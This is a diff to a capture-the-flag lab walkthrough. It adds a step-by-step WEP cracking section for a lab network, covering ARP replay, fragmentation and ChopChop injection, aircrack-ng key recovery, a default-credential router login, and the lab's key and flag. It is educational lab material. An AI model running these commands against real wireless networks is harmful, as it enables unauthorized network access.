@@ -1,5 +1,16 @@
 # WiFi Hacking Lab — Full Walkthrough
 
+> **This lab has two networks — each with its own flag.**
+>
+> | Network | Difficulty | Flag Location |
+> |---------|-----------|---------------|
+> | CorpNet (WPA2-PSK) | Beginner | `http://10.0.0.1` dashboard |
+> | CorpNet-Legacy (WEP) | Intermediate | `http://10.0.1.1` dashboard |
+
+---
+
+# Part 1: WPA2 Attack (CorpNet)
+
 > **Difficulty:** Beginner
 > **Objective:** Crack a WPA2 network, sniff cleartext HTTP credentials, and capture the flag from a router admin panel.
 > **Flag:** Found on the router dashboard after login.
@@ -435,7 +446,7 @@ curl -s -c /tmp/cookies -b /tmp/cookies \
 
 ---
 
-## Concepts Covered
+## WPA2 Concepts Covered
 
 - **Monitor mode**: Switching a wireless interface to passively capture all frames
 - **Wireless reconnaissance**: Using `airodump-ng` to enumerate APs, channels, encryption, and connected clients
@@ -445,3 +456,194 @@ curl -s -c /tmp/cookies -b /tmp/cookies \
 - **Traffic decryption**: Using `airdecap-ng` with the known PSK to decrypt WPA2-encrypted frames
 - **Cleartext protocol exploitation**: HTTP transmits form data (including passwords) in plaintext — this is why HTTPS matters
 - **Post-exploitation**: Using gathered credentials to access additional systems (lateral movement)
+
+---
+
+# Part 2: WEP Attack (CorpNet-Legacy)
+
+> **Difficulty:** Intermediate
+> **Objective:** Crack a WEP-protected network using IV collection attacks and capture the flag from the router admin panel.
+> **Flag:** Found on the router dashboard at `http://10.0.1.1` after login.
+
+---
+
+## Lab Overview
+
+A legacy corporate WiFi network called **CorpNet-Legacy** is broadcasting on channel 3, protected with WEP (Open System Authentication). A client device is connected and periodically sends ARP requests and HTTP login requests, generating WEP-encrypted IVs.
+
+### What You Have
+
+| Resource | Details |
+|----------|---------|
+| Target SSID | CorpNet-Legacy |
+| Target BSSID | DC:A6:32:F1:4E:C1 |
+| Security | WEP (40-bit key) |
+| Channel | 3 |
+| Gateway | 10.0.1.1 |
+| WEP wordlist | `/opt/wordlists/wep-keys.txt` (1000 hex keys) |
+
+---
+
+## Step 1 — Enable Monitor Mode
+
+```bash
+ip link set wlan1 down
+iw dev wlan1 set type monitor
+ip link set wlan1 up
+```
+
+---
+
+## Step 2 — Discover the WEP Network
+
+```bash
+airodump-ng wlan1
+```
+
+You should see CorpNet-Legacy on channel 3 with WEP encryption. Note the BSSID.
+
+---
+
+## Step 3 — Capture WEP IVs
+
+Lock to channel 3 and start capturing:
+
+```bash
+airodump-ng -c 3 --bssid DC:A6:32:F1:4E:C1 -w /opt/loot/wep_capture wlan1
+```
+
+Leave this running. The `#Data` column shows the number of captured IVs. You need at least **~20,000 IVs** for a reliable crack (PTW method), or **~40,000+** for the older Korek method.
+
+---
+
+## Step 4 — Accelerate IV Collection (ARP Replay Attack)
+
+The client generates some traffic, but it's slow. Speed up IV collection with an ARP replay attack.
+
+### 4a — Fake Authentication
+
+First, associate with the AP (required for injection):
+
+```bash
+aireplay-ng -1 0 -e "CorpNet-Legacy" -a DC:A6:32:F1:4E:C1 wlan1
+```
+
+### 4b — ARP Replay
+
+```bash
+aireplay-ng -3 -b DC:A6:32:F1:4E:C1 wlan1
+```
+
+This captures an ARP request from the network and replays it repeatedly, causing the AP to respond with new IVs each time. Watch the `#Data` count in airodump-ng climb rapidly.
+
+> **Alternative attacks for IV generation:**
+>
+> **Fragmentation attack** (works without existing traffic):
+> ```bash
+> aireplay-ng -5 -b DC:A6:32:F1:4E:C1 wlan1
+> packetforge-ng -0 -a DC:A6:32:F1:4E:C1 -h <YOUR_MAC> \
+>   -l 255.255.255.255 -k 10.0.1.1 -y fragment*.xor -w /opt/loot/forged_arp.cap
+> aireplay-ng -2 -r /opt/loot/forged_arp.cap wlan1
+> ```
+>
+> **ChopChop attack** (alternative to fragmentation):
+> ```bash
+> aireplay-ng -4 -b DC:A6:32:F1:4E:C1 wlan1
+> # Then forge and inject as above
+> ```
+
+---
+
+## Step 5 — Crack the WEP Key
+
+Once you have enough IVs (~20,000+), crack the key:
+
+```bash
+aircrack-ng /opt/loot/wep_capture-01.cap
+```
+
+The output will show:
+
+```
+                                 Aircrack-ng 1.7
+
+                 [00:00:01] Tested XXX keys (got XXXXX IVs)
+
+   KB    depth   byte(vote)
+    0    0/  1   33(XXX) ...
+    1    0/  1   44(XXX) ...
+    2    0/  1   55(XXX) ...
+    3    0/  1   22(XXX) ...
+    4    0/  1   11(XXX) ...
+
+             KEY FOUND! [ 33:44:55:22:11 ]
+	Decrypted correctly: 100%
+```
+
+**The WEP key is `33:44:55:22:11`.**
+
+> **Alternative: Bruteforce with wordlist**
+> ```bash
+> python3 /opt/wep-bruteforce.py /opt/loot/wep_capture-01.cap /opt/wordlists/wep-keys.txt
+> ```
+
+---
+
+## Step 6 — Connect to the WEP Network
+
+```bash
+ip link set wlan1 down
+iw dev wlan1 set type managed
+ip link set wlan1 up
+
+iwconfig wlan1 essid "CorpNet-Legacy" key 3344-5522-11
+dhclient wlan1
+```
+
+Verify:
+
+```bash
+ip addr show wlan1
+ping -c 3 10.0.1.1
+```
+
+---
+
+## Step 7 — Access the Router and Capture the Flag
+
+```bash
+curl -s -c /tmp/cookies -b /tmp/cookies \
+    -X POST http://10.0.1.1/login \
+    -d "username=admin&password=admin" \
+    -L | grep -oP 'FLAG\{[^}]+\}'
+```
+
+Or open Chromium via RDP and browse to `http://10.0.1.1`.
+
+**The flag is `FLAG{w3p_1s_d3ad_l0ng_l1v3_wpa3}`.**
+
+---
+
+## WEP Attack Summary
+
+| Step | Action | Tool | Key Result |
+|------|--------|------|------------|
+| 1 | Monitor mode | `iw` | `wlan1` ready to sniff |
+| 2 | Discover networks | `airodump-ng` | Found CorpNet-Legacy on CH 3 |
+| 3 | Capture IVs | `airodump-ng` | Collecting WEP initialization vectors |
+| 4 | ARP replay | `aireplay-ng` | Rapid IV generation |
+| 5 | Crack WEP key | `aircrack-ng` | Key: `33:44:55:22:11` |
+| 6 | Connect | `iwconfig` | Got IP on 10.0.1.0/24 |
+| 7 | Capture flag | `curl` / Chromium | **FLAG found on dashboard** |
+
+---
+
+## WEP Concepts Covered
+
+- **WEP encryption weaknesses**: WEP uses RC4 with weak IV generation, making statistical key recovery possible
+- **IV collection**: Each WEP-encrypted packet leaks information about the key through its initialization vector
+- **ARP replay attack**: Replaying captured ARP packets to force the AP to generate new IVs rapidly
+- **Fragmentation attack**: Obtaining a keystream fragment to forge arbitrary packets without knowing the full key
+- **ChopChop attack**: Decrypting a WEP packet one byte at a time without knowing the key
+- **PTW attack**: Pyshkin-Tews-Weinmann statistical attack — needs only ~20,000 IVs (much faster than original FMS/Korek)
+- **Why WEP is broken**: The fundamental design flaw is reusing short IVs with RC4, making key recovery inevitable given enough traffic
